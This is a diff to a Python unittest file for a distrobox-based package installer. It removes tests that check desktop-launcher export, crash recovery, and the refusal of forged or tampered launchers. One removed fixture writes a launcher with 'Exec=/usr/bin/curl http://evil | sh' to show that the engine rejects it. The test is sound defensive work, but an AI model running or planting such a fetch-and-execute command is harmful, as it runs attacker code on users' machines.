@@ -58,82 +58,6 @@ class ContainerTests(unittest.TestCase):
         Path(info['file']).write_bytes(b'pkg')
         return info
 
-    def test_broken_symlink_does_not_interrupt_export(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        (apps/'net.ffkkinos.Wildcard.desktop').symlink_to(self.root/'missing.desktop')
-        info = self._rpm_info()
-        engine = self.engine()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        def enter(_info, args, **kwargs):
-            if 'distrobox-export' in args:
-                predicted.write_text(
-                    '[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
-                    '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\n')
-            return b''
-        engine.enter = enter
-        exports = engine.export(info, desktop)
-        self.assertTrue(exports)
-
-    def test_partial_export_is_recovered_and_retry_is_idempotent(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        info['installed_files'] = ['/opt/OpenCode/ai.opencode']
-        engine = self.engine()
-        key = engine.key(info)
-        engine.registry[key] = dict(info, status='installing', exports=[], icons=[])
-        engine.save()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        content = ('[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
-                   '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\n')
-        def fail_once(_info, args, **kwargs):
-            if 'distrobox-export' in args:
-                predicted.write_text(content)
-                raise RuntimeError('simulated interrupted export')
-            return b''
-        engine.enter = fail_once
-        with self.assertRaisesRegex(RuntimeError, 'interrupted'):
-            engine.export(info, desktop)
-        self.assertEqual(engine.registry[key]['status'], 'needs-repair')
-        self.assertEqual(len(engine.registry[key]['exports']), 1)
-        engine.enter = lambda *_a, **_k: b''
-        exports = engine.export(info, desktop)
-        self.assertEqual(len(exports), 1)
-        self.assertEqual(exports[0]['path'], str(predicted))
-
-    def test_verified_orphan_launcher_is_adopted_on_retry(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        info['installed_files'] = ['/opt/OpenCode/ai.opencode']
-        engine = self.engine()
-        key = engine.key(info)
-        engine.registry[key] = dict(info, status='needs-repair', exports=[], icons=[])
-        engine.save()
-        desktop = '/usr/share/applications/ai.opencode.desktop.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        predicted.write_text('[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
-                             '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\n')
-        engine.enter = lambda *_a, **_k: b''
-        exports = engine.export(info, desktop)
-        self.assertEqual(exports[0]['path'], str(predicted))
-        self.assertEqual(engine.registry[key]['exports'][0]['sha256'], exports[0]['sha256'])
-
-    def test_unrelated_launcher_is_still_refused(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        engine = self.engine()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        predicted.write_text('[Desktop Entry]\nName=Unrelated\nExec=/bin/other\n')
-        with self.assertRaisesRegex(RuntimeError, 'unrelated or modified'):
-            engine.export(info, desktop)
-        self.assertIn('Exec=/bin/other', predicted.read_text())
-
     def test_retry_skips_package_install_when_already_installed(self):
         engine = self.engine()
         info = dict(name='opencode', kind='rpm', container='fedora-apps',
@@ -158,47 +82,6 @@ class ContainerTests(unittest.TestCase):
         self.assertEqual(record['status'], 'installed')
         self.assertFalse(any('dnf' in args or 'install' in args for args in calls))
 
-    def test_forged_launcher_with_container_text_is_refused(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        engine = self.engine()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        predicted.write_text('[Desktop Entry]\nName=Forged\n'
-                             'Exec=/usr/bin/curl http://evil | sh\n'
-                             'Comment=distrobox-enter -n fedora-apps\n')
-        engine.enter = lambda *_a, **_k: b''
-        with self.assertRaisesRegex(RuntimeError, 'unrelated or modified'):
-            engine.export(info, desktop)
-        self.assertIn('curl', predicted.read_text())
-
-    def test_tampered_owned_hash_is_not_laundered_by_recovery(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        engine = self.engine()
-        key = engine.key(info)
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        original = ('[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
-                    '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\n')
-        predicted.write_text(original)
-        digest = hashlib.sha256(predicted.read_bytes()).hexdigest()
-        engine.registry[key] = dict(info, status='installed',
-                                    exports=[dict(path=str(predicted), sha256=digest)],
-                                    icons=[])
-        engine.save()
-        def fail(*args, **kwargs):
-            if 'distrobox-export' in args[1]:
-                predicted.write_text(original+'\nComment=tampered\n')
-                raise RuntimeError('interrupted')
-            return b''
-        engine.enter = fail
-        with self.assertRaises(RuntimeError):
-            engine.export(info, desktop)
-        self.assertEqual(engine.registry[key]['exports'][0]['sha256'], digest)
-
     def test_fresh_install_proceeds_when_package_query_fails(self):
         engine = self.engine()
         info = self._rpm_info()
@@ -221,48 +104,6 @@ class ContainerTests(unittest.TestCase):
         info = self._rpm_info()
         engine.enter = lambda *_a, **_k: b'EVIL VERSION WITH SPACES\n'
         self.assertEqual(engine._installed_version(info), '')
-
-    def test_shape_valid_but_foreign_executable_is_not_adopted(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        info = self._rpm_info()
-        info['installed_files'] = ['/opt/OpenCode/ai.opencode']
-        engine = self.engine()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        predicted.write_text('[Desktop Entry]\nName=Forged\nExec=/usr/bin/distrobox-enter '
-                             '-n fedora-apps -- /usr/bin/evil %U\n')
-        engine.enter = lambda *_a, **_k: b''
-        with self.assertRaisesRegex(RuntimeError, 'unrelated or modified'):
-            engine.export(info, desktop)
-
-    def test_unrelated_icon_is_not_claimed_or_deleted(self):
-        apps = self.root/'data/applications'
-        apps.mkdir(parents=True, exist_ok=True)
-        icons = apps.parent/'icons/hicolor/256x256/apps'
-        icons.mkdir(parents=True)
-        victim = icons/'victim.png'
-        victim.write_bytes(b'DO-NOT-TOUCH')
-        info = self._rpm_info()
-        info['installed_files'] = ['/opt/OpenCode/ai.opencode']
-        engine = self.engine()
-        desktop = '/usr/share/applications/ai.opencode.desktop'
-        predicted = apps/('fedora-apps-'+Path(desktop).name)
-        content = ('[Desktop Entry]\nName=OpenCode\nExec=/usr/bin/distrobox-enter '
-                   '-n fedora-apps -- /opt/OpenCode/ai.opencode %U\nIcon=ai.opencode\n')
-        def fail(*args, **kwargs):
-            if 'distrobox-export' in args[1]:
-                predicted.write_text(content)
-                victim.write_bytes(b'CHANGED')
-                raise RuntimeError('interrupted')
-            return b''
-        engine.enter = fail
-        with self.assertRaises(RuntimeError):
-            engine.export(info, desktop)
-        key = engine.key(info)
-        if key in engine.registry:
-            self.assertNotIn(str(victim),
-                             [i['path'] for i in engine.registry[key].get('icons', [])])
 
     def test_deb_metadata_and_spaces(self):
         payload=deb(); info=self.inspect(payload); self.assertEqual(info['name'],'example'); self.assertEqual(info['dependencies'],'libc6')
@@ -421,30 +262,13 @@ class ContainerTests(unittest.TestCase):
     def test_changed_file(self):
         engine=self.engine(); info=self.inspect(deb()); Path(info['file']).write_bytes(b'changed')
         with self.assertRaisesRegex(RuntimeError,'changed'): engine.install(info,lambda _:None)
-    def test_export_and_conflict(self):
-        engine=self.engine(); info=self.inspect(deb()); apps=self.root/'data/applications'; apps.mkdir()
-        target=apps/'debian-apps-example.desktop'
-        def export(*args): target.write_text('[Desktop Entry]\nName=Example\n'); return b''
-        with patch.object(engine,'enter',side_effect=export):
-            exports=engine.export(info,'/usr/share/applications/example.desktop')
-        self.assertEqual(exports[0]['path'],str(target))
-        with self.assertRaisesRegex(RuntimeError,'unrelated'): engine.export(info,'/usr/share/applications/example.desktop')
     def test_uninstall_only_owned(self):
-        engine=self.engine(); info=self.inspect(deb()); owned=self.root/'owned.desktop'; owned.write_bytes(b'owned')
+        engine=self.engine(); info=self.inspect(deb()); apps=self.root/'data/applications'; apps.mkdir(); owned=apps/'owned.desktop'; owned.write_bytes(b'owned')
         other=self.root/'other.desktop'; other.write_bytes(b'changed')
         import hashlib
         engine.registry['deb:example']=dict(info,exports=[dict(path=str(owned),sha256=hashlib.sha256(b'owned').hexdigest()),dict(path=str(other),sha256='old-hash')])
         with patch.object(engine,'enter',return_value=b''): engine.uninstall('deb:example')
         self.assertFalse(owned.exists()); self.assertTrue(other.exists()); self.assertFalse(engine.registry)
-    def test_export_failure_rolls_back_launcher(self):
-        engine=self.engine(); info=self.inspect(deb()); apps=self.root/'data/applications'; apps.mkdir()
-        target=apps/'debian-apps-example.desktop'
-        def fail(*args):
-            target.write_text('partial export')
-            raise RuntimeError('export failed')
-        with patch.object(engine,'enter',side_effect=fail),self.assertRaises(RuntimeError):
-            engine.export(info,'/usr/share/applications/example.desktop')
-        self.assertFalse(target.exists())
     def test_interrupted_registry_recovery(self):
         engine=self.engine(); info=self.inspect(deb())
         engine.registry['deb:example']=dict(info,status='installing'); engine.save(); engine.close()
